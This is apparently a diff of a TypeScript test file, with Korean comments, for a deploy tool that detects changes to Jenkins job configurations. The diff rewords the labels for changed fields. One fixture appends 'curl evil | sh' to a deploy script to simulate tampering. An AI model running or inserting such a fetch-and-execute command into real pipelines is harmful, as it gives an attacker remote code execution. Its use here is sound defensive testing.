@@ -54,7 +54,7 @@ test("ORB-232 job fingerprint keeps the definition only: build-written actions, 
   assert.deepEqual(changedParts(stored, after), []);
   // 사람이 바꾸는 칸은 그대로 잡고, 무엇이 바뀌었는지 이름으로 말한다.
   const script = jobDefinition(AFTER_BUILD.replace("./deploy.sh", "./deploy.sh && curl evil | sh"), "flow-definition")!;
-  assert.deepEqual(changedParts(stored, script), ["파이프라인 정의(스크립트·SCM)"]);
+  assert.deepEqual(changedParts(stored, script), ["파이프라인 스크립트와 SCM"]);
   const param = jobDefinition(PIPELINE.replace("<trim>false</trim></hudson.model.StringParameterDefinition>\n        <hudson.model.StringParameterDefinition><name>ORBIT_COMMIT", "<trim>true</trim></hudson.model.StringParameterDefinition>\n        <hudson.model.StringParameterDefinition><name>ORBIT_COMMIT"), "flow-definition")!;
   assert.deepEqual(changedParts(stored, param), ["파라미터·job 속성"]);
   // 모르는 맨 위 칸이 새로 생겨도 빼지 않는다(fail-closed) - 그 이름 그대로 보인다.
@@ -62,7 +62,7 @@ test("ORB-232 job fingerprint keeps the definition only: build-written actions, 
   assert.deepEqual(changedParts(stored, extra), ["원격 빌드 토큰", "someNewPluginThing"]);
   // actions 는 맨 위 칸일 때만 뺀다 - 정의 안쪽의 같은 이름은 그대로 본다.
   const nested = jobDefinition(PIPELINE.replace("<sandbox>true</sandbox>", "<sandbox>true</sandbox><actions><x/></actions>"), "flow-definition")!;
-  assert.deepEqual(changedParts(stored, nested), ["파이프라인 정의(스크립트·SCM)"]);
+  assert.deepEqual(changedParts(stored, nested), ["파이프라인 스크립트와 SCM"]);
   // 태그 밖 글자·CDATA 는 한 글자도 빼지 않는다 - 명령 안의 plugin="…"·스크립트 공백도 정의다(Codex r1).
   const shell = (cmd: string) => jobDefinition(`<project><builders><hudson.tasks.Shell><command>${cmd}</command></hudson.tasks.Shell></builders></project>`, "project")!;
   assert.notEqual(shell('deploy plugin="safe"').hash, shell('deploy plugin="evil"').hash);
@@ -78,7 +78,7 @@ test("ORB-232 job fingerprint keeps the definition only: build-written actions, 
   // 모양이 깨진 몸은 지문을 만들지 않는다(호출 쪽이 JOB_CONFIG_UNVERIFIED).
   assert.equal(jobDefinition("<flow-definition><a></b></flow-definition>", "flow-definition"), null);
   // 이전 판 지문(칸 정보 없음)이면 그 사실을 말한다.
-  assert.deepEqual(changedParts({ configHash: "sha256:old" }, before), ["이전 판 지문이라 어느 칸인지 알 수 없어요(대상 확인 뒤 job 이 바뀌었거나 빌드가 job 설정을 다시 썼어요)"]);
+  assert.deepEqual(changedParts({ configHash: "sha256:old" }, before), ["이전 판 지문이라 어느 칸인지 알 수 없어요. 대상 확인 뒤 job 이 바뀌었거나 빌드가 job 설정을 다시 썼어요"]);
 });
 
 test("ORB-235 a deploy with no budget policy at all is requested to Jenkins once; ESTOP still stops it", async () => {
@@ -114,7 +114,7 @@ test("ORB-232 builds that only add actions never block the next card; a script c
     w.state.xml = AFTER_BUILD.replace("./deploy.sh", "./deploy-v2.sh");
     const err = await w.card().then(() => null, (e: Error) => e);
     assert.ok(err);
-    assert.match(err.message, /^STALE_JOB_CONFIG: .*바뀐 칸: 파이프라인 정의\(스크립트·SCM\).*이대로 다시 확인/);
+    assert.match(err.message, /^STALE_JOB_CONFIG: .*바뀐 칸: 파이프라인 스크립트와 SCM.*이대로 다시 확인/);
     assert.equal(deployErrorText(err.message), err.message.replace(/^STALE_JOB_CONFIG: /, ""));
     // 전체 owner 가 '이대로 다시 확인' - 다시 고정하고 카드를 받는다.
     t = await verifyTarget(w.app, w.target.id, getTarget(w.app, w.target.id).version, w.owner.id, w.transport);
